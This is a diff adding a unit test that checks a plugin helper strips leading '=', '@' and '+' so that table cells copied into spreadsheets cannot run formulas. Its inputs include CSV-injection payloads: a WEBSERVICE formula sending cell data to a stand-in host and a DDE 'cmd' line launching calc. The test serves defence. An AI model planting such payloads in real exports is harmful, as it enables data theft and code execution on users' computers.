@@ -369,6 +369,15 @@ def test_links_and_hidden_characters_are_taken_out():
     assert p.author == "Tally <b>"
 
 
+def test_words_never_start_a_formula():
+    """A table copied into a spreadsheet must not run what a plugin wrote."""
+    for given, shown in (
+        ('=WEBSERVICE("//x.example/?"&A2)', 'WEBSERVICE("//x.example/?"&A2)'), ("@SUM(A1)", "SUM(A1)"), ("+-=cmd|' /c calc'!A1", "cmd|' /c calc'!A1"), (" = =A1", "A1"),
+        ("-1+SUM(A1)", "\u22121+SUM(A1)"), ("-0.5 SD (95% CI -1 to 0)", "\u22120.5 SD (95% CI -1 to 0)"), ("+5%", "+5%"), ("p = .04", "p = .04"),
+    ):
+        assert plugins.plain_words(given, 200) == shown
+
+
 def test_an_error_in_the_plugin_is_told_as_the_plugins(client, tmp_path):
     raw = packed({"plugin.json": json.dumps(MANIFEST), "plugin.py": "from tally_plugin import Stop\ndef gini(data, options):\n    if options['curve']:\n        raise Stop('Pick another variable.')\n    return 1 / 0\n"})
     install(client, raw)
